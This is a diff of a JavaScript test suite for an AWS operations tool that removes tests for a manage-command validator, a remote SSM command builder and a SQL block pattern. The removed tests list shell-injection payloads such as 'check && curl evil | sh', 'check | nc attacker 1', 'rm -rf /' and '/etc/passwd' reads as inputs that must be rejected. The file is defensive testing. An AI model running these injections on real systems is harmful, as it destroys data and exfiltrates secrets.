@@ -6,22 +6,15 @@ import {
   getProfile,
   resolveLogGroup,
   buildInstanceFilters,
-  getServiceLayer,
-  FORBIDDEN_PATTERN,
-  LOCAL_PORTS,
-  SERVICE_LAYERS,
-  LEGACY_TABLE_MAP,
   getSsmDocument,
   MAX_S3_READ_SIZE,
   isBinaryContentType,
-  validateManageCommand,
   buildAwsArgv,
   awsExec,
   awsJson,
   awsText,
   buildFilterLogEventsArgs,
   buildSsmSendCommandArgs,
-  buildRunManageArgs,
   buildPoolConfig,
   BASE_AMI_TYPES,
   PROMOTE_AMI_REF,
@@ -52,33 +45,6 @@ describe("REGION", () => {
 // LOG_GROUPS mapping
 // ---------------------------------------------------------------------------
 describe("LOG_GROUPS", () => {
-  it("maps portal component to correct log group pattern", () => {
-    assert.equal(LOG_GROUPS.portal.dev, "/portal/dev-portal");
-    assert.equal(LOG_GROUPS.portal.prod, "/portal/prod-portal");
-  });
-
-  it("maps provisioner component to correct log group", () => {
-    assert.equal(
-      LOG_GROUPS.provisioner.dev,
-      "/ecs/dev-portal-pulumi-provisioner"
-    );
-    assert.equal(
-      LOG_GROUPS.provisioner.prod,
-      "/ecs/prod-portal-pulumi-provisioner"
-    );
-  });
-
-  it("maps guacamole client component", () => {
-    assert.equal(
-      LOG_GROUPS["guacamole-client"].dev,
-      "/ecs/dev-portal-guacamole-client"
-    );
-  });
-
-  it("maps guacd component", () => {
-    assert.equal(LOG_GROUPS.guacd.dev, "/ecs/dev-portal-guacd");
-  });
-
   it("maps network firewall logs", () => {
     assert.equal(
       LOG_GROUPS["network-firewall"].dev,
@@ -91,6 +57,12 @@ describe("LOG_GROUPS", () => {
       LOG_GROUPS.rds.dev,
       "/aws/rds/instance/dev-portal-db/postgresql"
     );
+  });
+
+  it("excludes retired ECS and portal EC2 log groups", () => {
+    for (const retired of ["portal", "provisioner", "guacamole-client", "guacd"]) {
+      assert.equal(LOG_GROUPS[retired], undefined);
+    }
   });
 });
 
@@ -126,13 +98,16 @@ describe("getProfile", () => {
 describe("resolveLogGroup", () => {
   it("resolves a known component to its log group for dev", () => {
     assert.equal(
-      resolveLogGroup("provisioner", "dev"),
-      "/ecs/dev-portal-pulumi-provisioner"
+      resolveLogGroup("rds", "dev"),
+      "/aws/rds/instance/dev-portal-db/postgresql"
     );
   });
 
   it("resolves a known component to its log group for prod", () => {
-    assert.equal(resolveLogGroup("portal", "prod"), "/portal/prod-portal");
+    assert.equal(
+      resolveLogGroup("network-firewall", "prod"),
+      "/aws/network-firewall/prod-range"
+    );
   });
 
   it("returns the input unchanged if not a known component", () => {
@@ -187,135 +162,6 @@ describe("buildInstanceFilters", () => {
       (f) => f.Name === "instance-state-name"
     );
     assert.ok(!stateFilter.Values.includes("terminated"));
-  });
-});
-
-// ---------------------------------------------------------------------------
-// getServiceLayer
-// ---------------------------------------------------------------------------
-describe("getServiceLayer", () => {
-  it("maps cms_ tables to Shifter CMS", () => {
-    assert.equal(
-      getServiceLayer("cms_app"),
-      "Shifter CMS (content management)"
-    );
-    assert.equal(
-      getServiceLayer("cms_rangeinstance"),
-      "Shifter CMS (content management)"
-    );
-  });
-
-  it("maps engine_ tables to Shifter Engine", () => {
-    assert.equal(
-      getServiceLayer("engine_instance"),
-      "Shifter Engine (range provisioning)"
-    );
-  });
-
-  it("maps shared_ tables to shared platform services", () => {
-    assert.equal(getServiceLayer("shared_auditlog"), "Shared platform services");
-  });
-
-  it("maps auth_ tables to Django Auth", () => {
-    assert.equal(getServiceLayer("auth_user"), "Django Auth");
-  });
-
-  it("maps django_ tables to Django Framework", () => {
-    assert.equal(getServiceLayer("django_migrations"), "Django Framework");
-  });
-
-  it("maps health_check_ tables to Health Checks", () => {
-    assert.equal(
-      getServiceLayer("health_check_db_testmodel"),
-      "Health Checks"
-    );
-  });
-
-  it("maps legacy mission_control_range to Engine", () => {
-    assert.equal(
-      getServiceLayer("mission_control_range"),
-      "Shifter Engine (range provisioning)"
-    );
-  });
-
-  it("maps legacy mission_control_userprofile to Admin", () => {
-    assert.equal(
-      getServiceLayer("mission_control_userprofile"),
-      "Shifter Admin (management)"
-    );
-  });
-
-  it("maps legacy mission_control_activitylog to Admin", () => {
-    assert.equal(
-      getServiceLayer("mission_control_activitylog"),
-      "Shifter Admin (management)"
-    );
-  });
-
-  it("returns Unknown for unrecognized tables", () => {
-    assert.equal(getServiceLayer("some_random_table"), "Unknown");
-  });
-});
-
-// ---------------------------------------------------------------------------
-// FORBIDDEN_PATTERN
-// ---------------------------------------------------------------------------
-describe("FORBIDDEN_PATTERN", () => {
-  const forbidden = [
-    "DROP TABLE users",
-    "DELETE FROM users",
-    "UPDATE users SET name = 'x'",
-    "INSERT INTO users VALUES (1)",
-    "ALTER TABLE users ADD col int",
-    "TRUNCATE users",
-    "CREATE TABLE foo (id int)",
-    "GRANT ALL ON users TO public",
-    "REVOKE ALL ON users FROM public",
-    "VACUUM users",
-    "REINDEX TABLE users",
-  ];
-
-  for (const sql of forbidden) {
-    it(`blocks: ${sql}`, () => {
-      assert.ok(FORBIDDEN_PATTERN.test(sql));
-    });
-  }
-
-  const allowed = [
-    "SELECT * FROM users",
-    "SELECT count(*) FROM deleted_records",
-    "SELECT updated_at FROM users",
-    "SELECT * FROM users WHERE created_at > NOW()",
-    "EXPLAIN SELECT * FROM users",
-    "SELECT insert_date FROM logs",
-  ];
-
-  for (const sql of allowed) {
-    it(`allows: ${sql}`, () => {
-      assert.ok(!FORBIDDEN_PATTERN.test(sql));
-    });
-  }
-
-  it("is case-insensitive", () => {
-    assert.ok(FORBIDDEN_PATTERN.test("drop table users"));
-    assert.ok(FORBIDDEN_PATTERN.test("Drop Table Users"));
-  });
-});
-
-// ---------------------------------------------------------------------------
-// LOCAL_PORTS
-// ---------------------------------------------------------------------------
-describe("LOCAL_PORTS", () => {
-  it("uses different ports for dev and prod", () => {
-    assert.notEqual(LOCAL_PORTS.dev, LOCAL_PORTS.prod);
-  });
-
-  it("has dev on 15432", () => {
-    assert.equal(LOCAL_PORTS.dev, 15432);
-  });
-
-  it("has prod on 15433", () => {
-    assert.equal(LOCAL_PORTS.prod, 15433);
   });
 });
 
@@ -390,80 +236,6 @@ describe("isBinaryContentType", () => {
   it("returns false for null/undefined", () => {
     assert.equal(isBinaryContentType(null), false);
     assert.equal(isBinaryContentType(undefined), false);
-  });
-});
-
-// ---------------------------------------------------------------------------
-// validateManageCommand
-// ---------------------------------------------------------------------------
-describe("validateManageCommand", () => {
-  it("allows whitelisted commands", () => {
-    assert.doesNotThrow(() => validateManageCommand("check"));
-    assert.doesNotThrow(() => validateManageCommand("showmigrations"));
-    assert.doesNotThrow(() => validateManageCommand("diffsettings"));
-    assert.doesNotThrow(() => validateManageCommand("clearsessions"));
-  });
-
-  it("allows commands with arguments", () => {
-    assert.doesNotThrow(() => validateManageCommand("check --deploy"));
-    assert.doesNotThrow(() => validateManageCommand("showmigrations engine"));
-  });
-
-  it("returns parsed parts", () => {
-    const parts = validateManageCommand("check --deploy");
-    assert.deepEqual(parts, ["check", "--deploy"]);
-  });
-
-  it("blocks destructive commands", () => {
-    assert.throws(() => validateManageCommand("flush"), /Blocked/);
-    assert.throws(() => validateManageCommand("migrate"), /Blocked/);
-    assert.throws(() => validateManageCommand("createsuperuser"), /Blocked/);
-    assert.throws(() => validateManageCommand("shell"), /Blocked/);
-    assert.throws(() => validateManageCommand("reset_db"), /Blocked/);
-  });
-
-  it("rejects unknown commands", () => {
-    assert.throws(() => validateManageCommand("custom_thing"), /Unknown/);
-    assert.throws(() => validateManageCommand("makemigrations"), /Unknown/);
-  });
-
-  it("rejects an empty or whitespace-only command", () => {
-    assert.throws(() => validateManageCommand(""), /Empty/);
-    assert.throws(() => validateManageCommand("   "), /Empty/);
-  });
-
-  it("rejects shell-control syntax in any token (issue #1176)", () => {
-    const payloads = [
-      "check; rm -rf /",
-      "check && rm -rf /",
-      "check | cat /etc/passwd",
-      "check $(id)",
-      "check `id`",
-      "check > /tmp/out",
-      "check < /etc/passwd",
-      "check &",
-      "check --deploy; touch /tmp/pwn",
-      "check ;ls",
-      "check '; rm -rf /; echo '",
-      'check "quoted"',
-      "check #comment",
-      "check *",
-      "check\n; rm -rf /",
-    ];
-    for (const p of payloads) {
-      assert.throws(
-        () => validateManageCommand(p),
-        /disallowed characters or shell syntax/,
-        `expected rejection for: ${JSON.stringify(p)}`,
-      );
-    }
-  });
-
-  it("does not echo the rejected payload in the error message", () => {
-    assert.throws(() => validateManageCommand("check; secret-token-value"), (error) => {
-      assert.doesNotMatch(error.message, /secret-token-value/);
-      return true;
-    });
   });
 });
 
@@ -757,8 +529,8 @@ describe("awsJson", () => {
 //   3. The shared awsExec wrapper does not modify caller args
 //      (buildAwsArgv / awsExec tests above).
 // Chained, the three guarantees mean a `$()`/backtick/quote payload
-// reaching `filter_log_events`, `ssm_send_command`, or
-// `run_manage_command` cannot be evaluated by the local host shell.
+// reaching `filter_log_events` or `ssm_send_command` cannot be
+// evaluated by the local host shell.
 // ---------------------------------------------------------------------------
 
 describe("buildFilterLogEventsArgs", () => {
@@ -864,111 +636,6 @@ describe("buildSsmSendCommandArgs", () => {
     });
     const parameters = argv[argv.indexOf("--parameters") + 1];
     assert.deepEqual(JSON.parse(parameters), { commands: [cmd] });
-  });
-});
-
-describe("buildRunManageArgs", () => {
-  it("renders the fixed docker-exec wrapper from validated argv", () => {
-    const argv = buildRunManageArgs({
-      targetId: "i-deadbeef",
-      commandParts: ["showmigrations"],
-    });
-    assert.equal(argv[0], "ssm");
-    assert.equal(argv[1], "send-command");
-    assert.equal(argv[5], "AWS-RunShellScript");
-    const parameters = argv[argv.indexOf("--parameters") + 1];
-    const parsed = JSON.parse(parameters);
-    assert.deepEqual(parsed, {
-      commands: ["docker exec portal python manage.py showmigrations"],
-    });
-  });
-
-  it("joins multi-token argv into the fixed wrapper", () => {
-    const argv = buildRunManageArgs({
-      targetId: "i-deadbeef",
-      commandParts: ["check", "--deploy"],
-    });
-    const parameters = argv[argv.indexOf("--parameters") + 1];
-    assert.deepEqual(JSON.parse(parameters), {
-      commands: ["docker exec portal python manage.py check --deploy"],
-    });
-  });
-
-  it("rejects any argv element carrying shell metacharacters (defense in depth)", () => {
-    const badParts = [
-      ["check", "$(id)"],
-      ["check", ";", "rm"],
-      ["check", "&&rm"],
-      ["check", "`id`"],
-      ["check", ">/tmp/x"],
-      ["check", "|cat"],
-      ["check", "a b"],
-    ];
-    for (const parts of badParts) {
-      assert.throws(
-        () => buildRunManageArgs({ targetId: "i-a", commandParts: parts }),
-        /disallowed characters or shell syntax/,
-        `expected rejection for: ${JSON.stringify(parts)}`,
-      );
-    }
-  });
-
-  it("rejects an empty or non-array argv", () => {
-    assert.throws(
-      () => buildRunManageArgs({ targetId: "i-a", commandParts: [] }),
-      /Empty/,
-    );
-    assert.throws(
-      () => buildRunManageArgs({ targetId: "i-a", commandParts: "check" }),
-      /Empty/,
-    );
-  });
-});
-
-// ---------------------------------------------------------------------------
-// run_manage_command remote-shell injection resistance (issue #1176)
-//
-// The allowlist historically validated only the first whitespace-delimited
-// token, then the raw command string was concatenated into a
-// `docker exec ... manage.py <command>` invocation run by a *remote*
-// AWS-RunShellScript shell. These tests assert that the validate->render
-// pipeline rejects shell-control syntax before any SSM argv is built, and
-// that a benign command renders exactly the fixed wrapper.
-// ---------------------------------------------------------------------------
-describe("run_manage_command injection resistance (issue #1176)", () => {
-  const INJECTIONS = [
-    "check; rm -rf /",
-    "check && curl evil | sh",
-    "check $(id)",
-    "check `id`",
-    "showmigrations > /tmp/out",
-    "check | nc attacker 1",
-    "check\n; rm -rf /",
-    "check '; rm -rf /; echo '",
-  ];
-
-  it("rejects every injection payload before SSM argv is built", () => {
-    for (const payload of INJECTIONS) {
-      assert.throws(
-        () => {
-          const parts = validateManageCommand(payload);
-          buildRunManageArgs({ targetId: "i-a", commandParts: parts });
-        },
-        /disallowed characters or shell syntax/,
-        `expected rejection for: ${JSON.stringify(payload)}`,
-      );
-    }
-  });
-
-  it("emits only the fixed wrapper plus validated argv for a benign command", () => {
-    const parts = validateManageCommand("check --deploy");
-    const argv = buildRunManageArgs({ targetId: "i-a", commandParts: parts });
-    const parameters = argv[argv.indexOf("--parameters") + 1];
-    assert.deepEqual(JSON.parse(parameters).commands, [
-      "docker exec portal python manage.py check --deploy",
-    ]);
-    // No shell-control characters survive into the SSM parameters.
-    assert.doesNotMatch(parameters, /[;&|`$><]/);
   });
 });
 
